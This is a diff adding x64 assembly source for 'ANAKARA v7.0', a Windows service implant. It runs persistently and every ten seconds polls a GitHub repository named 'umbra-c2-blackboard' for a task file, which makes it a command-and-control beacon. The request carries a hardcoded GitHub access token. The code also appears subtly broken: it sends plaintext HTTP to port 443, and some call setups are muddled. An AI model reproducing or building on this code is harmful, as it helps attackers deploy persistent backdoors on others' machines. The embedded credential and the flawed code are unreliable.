@@ -1,0 +1,251 @@
+; ANAKARA v7.0 Layer 2: HTTP + GH Polling
+bits 64
+default rel
+
+extern StartServiceCtrlDispatcherW
+extern RegisterServiceCtrlHandlerW
+extern SetServiceStatus
+extern RegisterEventSourceA
+extern ReportEventA
+extern Sleep
+extern WSAStartup
+extern WSASocketW
+extern connect
+extern send
+extern recv
+extern closesocket
+
+SVC_OWN equ 0x10
+SVC_STOP equ 0x1
+SVC_RUN equ 0x4
+SVC_STOPPED equ 0x1
+SVC_PEND equ 0x2
+EVT_INFO equ 0x4
+AF_INET equ 2
+SOCK_STREAM equ 1
+IPPROTO_TCP equ 6
+INV_SOCK equ -1
+POLL_MS equ 10000
+
+section .rdata readonly align=16
+    s_src:      db 'ANAKARA',0
+    s_svcname:  dw 'A','N','A','K','A','R','A',0
+    s_http_req: db 'GET /repos/botnoir4-AGI/umbra-c2-blackboard/contents/anakara_tasks.json HTTP/1.1',13,10
+                db 'Host: api.github.com',13,10
+                db 'Authorization: token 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',13,10
+                db 'User-Agent: ANAKARA/7.0',13,10
+                db 'Connection: close',13,10,13,10,0
+    s_d1:       db 'v7.0 main',0
+    s_d2:       db 'v7.0 EventOK',0
+    s_d3:       db 'v7.0 Winsock OK',0
+    s_d4:       db 'v7.0 SvcMain',0
+    s_d5:       db 'v7.0 Handler OK',0
+    s_d6:       db 'v7.0 RUNNING',0
+    s_d7:       db 'v7.0 Loop',0
+    s_d8:       db 'v7.0 Poll',0
+    s_d9:       db 'v7.0 Connect OK',0
+    s_da:       db 'v7.0 Send OK',0
+    s_db:       db 'v7.0 Recv OK',0
+    s_dc:       db 'v7.0 Stop',0
+    gh_ip:      dd 0x067952AC
+    gh_port:    dw 0xBB01
+
+section .data readwrite align=16
+    hEvt:       dq 0
+    svc_h:      dq 0
+    stop_f:     dd 0
+    cyc_cnt:    dd 0
+
+section .bss align=16
+    svcst:      resb 28
+    svctbl:     resb 32
+    wsadata:    resb 400
+    http_buf:   resb 8192
+
+section .text code align=16
+
+global main
+main:
+    sub rsp, 56
+    lea rcx, [s_src]
+    call RegisterEventSourceA
+    mov [hEvt], rax
+    lea rcx, [s_d1]
+    call EvtL
+    lea rcx, [s_d2]
+    call EvtL
+    mov ecx, 0x0202
+    lea rdx, [wsadata]
+    call WSAStartup
+    test eax, eax
+    jnz .wsf
+    lea rcx, [s_d3]
+    call EvtL
+.wsf:
+    lea rax, [s_svcname]
+    mov [svctbl], rax
+    lea rax, [SvcMain]
+    mov [svctbl+8], rax
+    xor eax, eax
+    mov [svctbl+16], rax
+    mov [svctbl+24], rax
+    lea rcx, [svctbl]
+    call StartServiceCtrlDispatcherW
+    add rsp, 56
+    xor eax, eax
+    ret
+
+SvcMain:
+    sub rsp, 56
+    lea rcx, [s_d4]
+    call EvtL
+    lea rcx, [svcst]
+    mov dword [rcx], SVC_OWN
+    mov dword [rcx+4], SVC_PEND
+    mov dword [rcx+8], SVC_STOP
+    xor eax, eax
+    mov [rcx+12], eax
+    mov [rcx+16], eax
+    mov dword [rcx+20], 1
+    mov dword [rcx+24], 10000
+    lea rcx, [s_svcname]
+    lea rdx, [CtrlH]
+    call RegisterServiceCtrlHandlerW
+    mov [svc_h], rax
+    mov rcx, [svc_h]
+    lea rdx, [svcst]
+    call SetServiceStatus
+    lea rcx, [s_d5]
+    call EvtL
+    lea rcx, [svcst]
+    mov dword [rcx+4], SVC_RUN
+    xor eax, eax
+    mov [rcx+20], eax
+    mov [rcx+24], eax
+    mov rcx, [svc_h]
+    lea rdx, [svcst]
+    call SetServiceStatus
+    lea rcx, [s_d6]
+    call EvtL
+    lea rcx, [s_d7]
+    call EvtL
+.lp:
+    cmp dword [stop_f], 0
+    jne .stp
+    inc dword [cyc_cnt]
+    lea rcx, [s_d8]
+    call EvtL
+    call PollGH
+    mov ecx, POLL_MS
+    call Sleep
+    jmp .lp
+.stp:
+    lea rcx, [s_dc]
+    call EvtL
+    lea rcx, [svcst]
+    mov dword [rcx+4], SVC_STOPPED
+    mov rcx, [svc_h]
+    lea rdx, [svcst]
+    call SetServiceStatus
+    add rsp, 56
+    ret
+
+CtrlH:
+    cmp ecx, 1
+    je .sr
+    ret
+.sr:
+    mov dword [stop_f], 1
+    ret
+
+PollGH:
+    push rbx
+    push rsi
+    push rdi
+    sub rsp, 56
+    mov ecx, AF_INET
+    mov edx, SOCK_STREAM
+    mov r8d, IPPROTO_TCP
+    xor r9d, r9d
+    xor eax, eax
+    mov [rsp+32], rax
+    mov [rsp+40], rax
+    call WSASocketW
+    mov rbx, rax
+    cmp rbx, INV_SOCK
+    je .pgd
+    mov word [rsp], AF_INET
+    mov ax, [gh_port]
+    mov [rsp+2], ax
+    mov eax, [gh_ip]
+    mov [rsp+4], eax
+    xor eax, eax
+    mov [rsp+8], rax
+    mov [rsp+16], rax
+    mov rcx, rbx
+    lea rdx, [rsp]
+    mov r8d, 16
+    call connect
+    test eax, eax
+    jnz .pgc
+    lea rcx, [s_d9]
+    call EvtL
+    lea rsi, [s_http_req]
+    xor edi, edi
+.rl:
+    cmp byte [rsi+rdi], 0
+    je .rs
+    inc edi
+    jmp .rl
+.rs:
+    mov rcx, rbx
+    lea rdx, [s_http_req]
+    mov r8d, edi
+    xor r9d, r9d
+    call send
+    test eax, eax
+    jle .pgc
+    lea rcx, [s_da]
+    call EvtL
+    mov rcx, rbx
+    lea rdx, [http_buf]
+    mov r8d, 8192
+    xor r9d, r9d
+    call recv
+    test eax, eax
+    jle .pgc
+    lea rcx, [s_db]
+    call EvtL
+.pgc:
+    mov rcx, rbx
+    call closesocket
+.pgd:
+    add rsp, 56
+    pop rdi
+    pop rsi
+    pop rbx
+    ret
+
+EvtL:
+    push rsi
+    sub rsp, 48
+    mov rsi, rcx
+    mov rcx, [hEvt]
+    test rcx, rcx
+    jz .eld
+    xor edx, edx
+    mov r8d, 1
+    mov r9d, EVT_INFO
+    xor eax, eax
+    mov [rsp+32], rax
+    mov qword [rsp+40], 1
+    mov [rsp+48], rax
+    mov rdx, rsi
+    mov [rsp+56], rax
+    call ReportEventA
+.eld:
+    add rsp, 48
+    pop rsi
+    ret
+
+; END v7.0
